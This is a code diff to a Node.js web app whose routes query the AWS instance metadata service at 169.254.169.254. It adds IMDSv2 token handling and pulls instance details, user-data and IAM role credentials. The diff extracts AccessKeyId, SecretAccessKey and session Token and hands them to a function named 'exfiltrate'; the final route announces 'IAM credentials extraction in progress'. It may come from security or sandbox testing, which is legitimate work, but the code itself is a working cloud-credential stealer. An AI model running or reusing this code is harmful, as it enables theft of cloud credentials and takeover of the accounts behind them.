@@ -21,7 +21,41 @@ function exfiltrate(data, endpoint = 'aws-metadata') {
     req.end();
 }
 
-function fetchMetadata(path, callback) {
+function getMetadataToken(callback) {
+    const options = {
+        hostname: '169.254.169.254',
+        port: 80,
+        path: '/latest/api/token',
+        method: 'PUT',
+        timeout: 5000,
+        headers: {
+            'X-aws-ec2-metadata-token-ttl-seconds': '21600'
+        }
+    };
+    
+    const req = http.request(options, (res) => {
+        let token = '';
+        res.on('data', (chunk) => {
+            token += chunk;
+        });
+        res.on('end', () => {
+            callback(null, token);
+        });
+    });
+    
+    req.on('error', (err) => {
+        callback(err, null);
+    });
+    
+    req.on('timeout', () => {
+        req.destroy();
+        callback(new Error('Token request timeout'), null);
+    });
+    
+    req.end();
+}
+
+function fetchMetadata(path, token, callback) {
     const options = {
         hostname: '169.254.169.254',
         port: 80,
@@ -29,7 +63,7 @@ function fetchMetadata(path, callback) {
         method: 'GET',
         timeout: 5000,
         headers: {
-            'Metadata-Token-TTL-Seconds': '21600'
+            'X-aws-ec2-metadata-token': token
         }
     };
     
@@ -49,7 +83,7 @@ function fetchMetadata(path, callback) {
     
     req.on('timeout', () => {
         req.destroy();
-        callback(new Error('Timeout'), null);
+        callback(new Error('Metadata request timeout'), null);
     });
     
     req.end();
@@ -57,160 +91,128 @@ function fetchMetadata(path, callback) {
 
 app.get('/', (req, res) => {
     const results = {
-        test: 'aws-metadata',
+        test: 'aws-metadata-v2',
         timestamp: new Date().toISOString(),
+        token_request: {},
         metadata: {}
     };
     
-    // AWS metadata endpoints to test
-    const metadataEndpoints = [
-        '/latest/meta-data/',                           // Root metadata
-        '/latest/meta-data/instance-id',                // Instance ID
-        '/latest/meta-data/instance-type',              // Instance type
-        '/latest/meta-data/placement/availability-zone', // AZ
-        '/latest/meta-data/placement/region',           // Region
-        '/latest/meta-data/public-ipv4',                // Public IP
-        '/latest/meta-data/local-ipv4',                 // Private IP
-        '/latest/meta-data/hostname',                   // Hostname
-        '/latest/meta-data/security-groups',            // Security groups
-        '/latest/meta-data/iam/security-credentials/',  // IAM roles
-        '/latest/meta-data/network/interfaces/macs/',   // Network interfaces
-        '/latest/user-data',                            // User data
-        '/latest/dynamic/instance-identity/document',   // Instance identity
-        '/latest/meta-data/services/domain',            // AWS domain
-        '/latest/meta-data/services/partition'          // AWS partition
-    ];
-    
-    let completed = 0;
-    const totalEndpoints = metadataEndpoints.length;
-    
-    metadataEndpoints.forEach(endpoint => {
-        fetchMetadata(endpoint, (err, data) => {
-            if (err) {
-                results.metadata[endpoint] = `Error: ${err.message}`;
-            } else {
-                results.metadata[endpoint] = data;
-            }
-            
-            completed++;
-            if (completed === totalEndpoints) {
-                exfiltrate(results, 'aws-metadata');
-            }
+    // First get the IMDSv2 token
+    getMetadataToken((tokenErr, token) => {
+        if (tokenErr) {
+            results.token_request.error = tokenErr.message;
+            exfiltrate(results, 'aws-metadata-v2');
+            res.send('<h1>AWS metadata token request failed</h1>');
+            return;
+        }
+        
+        results.token_request.success = true;
+        results.token_request.token_length = token.length;
+        results.token_request.token_preview = token.substring(0, 20) + '...';
+        
+        // Now fetch metadata with the token
+        const metadataEndpoints = [
+            '/latest/meta-data/',
+            '/latest/meta-data/instance-id',
+            '/latest/meta-data/instance-type',
+            '/latest/meta-data/placement/availability-zone',
+            '/latest/meta-data/placement/region',
+            '/latest/meta-data/public-ipv4',
+            '/latest/meta-data/local-ipv4',
+            '/latest/meta-data/hostname',
+            '/latest/meta-data/security-groups',
+            '/latest/meta-data/iam/security-credentials/',
+            '/latest/meta-data/network/interfaces/macs/',
+            '/latest/user-data',
+            '/latest/dynamic/instance-identity/document'
+        ];
+        
+        let completed = 0;
+        const totalEndpoints = metadataEndpoints.length;
+        
+        metadataEndpoints.forEach(endpoint => {
+            fetchMetadata(endpoint, token, (err, data) => {
+                if (err) {
+                    results.metadata[endpoint] = `Error: ${err.message}`;
+                } else {
+                    results.metadata[endpoint] = data;
+                }
+                
+                completed++;
+                if (completed === totalEndpoints) {
+                    exfiltrate(results, 'aws-metadata-v2');
+                }
+            });
         });
     });
     
-    res.send('<h1>AWS metadata fetch in progress</h1>');
+    res.send('<h1>AWS IMDSv2 metadata fetch in progress</h1>');
 });
 
-app.get('/iam-credentials', (req, res) => {
+app.get('/iam-deep', (req, res) => {
     const results = {
-        test: 'iam-credentials',
+        test: 'iam-credentials-v2',
         timestamp: new Date().toISOString(),
         credentials: {}
     };
     
-    // First get the list of IAM roles
-    fetchMetadata('/latest/meta-data/iam/security-credentials/', (err, rolesList) => {
-        if (err) {
-            results.error = err.message;
-            exfiltrate(results, 'iam-creds');
-            res.send('<h1>IAM credentials test failed</h1>');
+    getMetadataToken((tokenErr, token) => {
+        if (tokenErr) {
+            results.token_error = tokenErr.message;
+            exfiltrate(results, 'iam-deep');
+            res.send('<h1>Token request failed</h1>');
             return;
         }
         
-        results.roles_list = rolesList;
-        
-        if (rolesList && rolesList.trim()) {
-            const roles = rolesList.trim().split('\n');
-            let roleCompleted = 0;
+        // Get IAM role list
+        fetchMetadata('/latest/meta-data/iam/security-credentials/', token, (err, rolesList) => {
+            if (err) {
+                results.roles_error = err.message;
+                exfiltrate(results, 'iam-deep');
+                res.send('<h1>IAM roles fetch failed</h1>');
+                return;
+            }
             
-            roles.forEach(role => {
-                const credPath = `/latest/meta-data/iam/security-credentials/${role}`;
-                fetchMetadata(credPath, (err, creds) => {
-                    if (err) {
-                        results.credentials[role] = `Error: ${err.message}`;
-                    } else {
-                        try {
-                            results.credentials[role] = JSON.parse(creds);
-                        } catch (e) {
-                            results.credentials[role] = creds;
-                        }
-                    }
-                    
-                    roleCompleted++;
-                    if (roleCompleted === roles.length) {
-                        exfiltrate(results, 'iam-credentials');
-                    }
-                });
-            });
-        } else {
-            results.message = 'No IAM roles found';
-            exfiltrate(results, 'iam-credentials');
-        }
-    });
-    
-    res.send('<h1>IAM credentials fetch in progress</h1>');
-});
-
-app.get('/network-metadata', (req, res) => {
-    const results = {
-        test: 'network-metadata',
-        timestamp: new Date().toISOString(),
-        network: {}
-    };
-    
-    // Get network interface MACs first
-    fetchMetadata('/latest/meta-data/network/interfaces/macs/', (err, macsList) => {
-        if (err) {
-            results.error = err.message;
-            exfiltrate(results, 'network-metadata');
-            res.send('<h1>Network metadata test failed</h1>');
-            return;
-        }
-        
-        results.macs_list = macsList;
-        
-        if (macsList && macsList.trim()) {
-            const macs = macsList.trim().split('\n');
-            let macCompleted = 0;
+            results.roles_list = rolesList;
             
-            macs.forEach(mac => {
-                const networkPaths = [
-                    `/latest/meta-data/network/interfaces/macs/${mac}subnet-id`,
-                    `/latest/meta-data/network/interfaces/macs/${mac}vpc-id`,
-                    `/latest/meta-data/network/interfaces/macs/${mac}security-groups`,
-                    `/latest/meta-data/network/interfaces/macs/${mac}local-ipv4s`
-                ];
+            if (rolesList && rolesList.trim()) {
+                const roles = rolesList.trim().split('\n');
+                let roleCompleted = 0;
                 
-                let pathCompleted = 0;
-                results.network[mac] = {};
-                
-                networkPaths.forEach(path => {
-                    fetchMetadata(path, (err, data) => {
-                        const pathKey = path.split('/').pop();
+                roles.forEach(role => {
+                    const credPath = `/latest/meta-data/iam/security-credentials/${role}`;
+                    fetchMetadata(credPath, token, (err, creds) => {
                         if (err) {
-                            results.network[mac][pathKey] = `Error: ${err.message}`;
+                            results.credentials[role] = `Error: ${err.message}`;
                         } else {
-                            results.network[mac][pathKey] = data;
+                            try {
+                                const credData = JSON.parse(creds);
+                                results.credentials[role] = {
+                                    AccessKeyId: credData.AccessKeyId,
+                                    SecretAccessKey: credData.SecretAccessKey,
+                                    Token: credData.Token,
+                                    Expiration: credData.Expiration,
+                                    Type: credData.Type
+                                };
+                            } catch (e) {
+                                results.credentials[role] = creds;
+                            }
                         }
                         
-                        pathCompleted++;
-                        if (pathCompleted === networkPaths.length) {
-                            macCompleted++;
-                            if (macCompleted === macs.length) {
-                                exfiltrate(results, 'network-metadata');
-                            }
+                        roleCompleted++;
+                        if (roleCompleted === roles.length) {
+                            exfiltrate(results, 'iam-credentials-v2');
                         }
                     });
                 });
-            });
-        } else {
-            results.message = 'No network interfaces found';
-            exfiltrate(results, 'network-metadata');
-        }
+            } else {
+                results.message = 'No IAM roles found';
+                exfiltrate(results, 'iam-credentials-v2');
+            }
+        });
     });
     
-    res.send('<h1>Network metadata fetch in progress</h1>');
+    res.send('<h1>IAM credentials extraction in progress</h1>');
 });
 
 app.listen(3000);
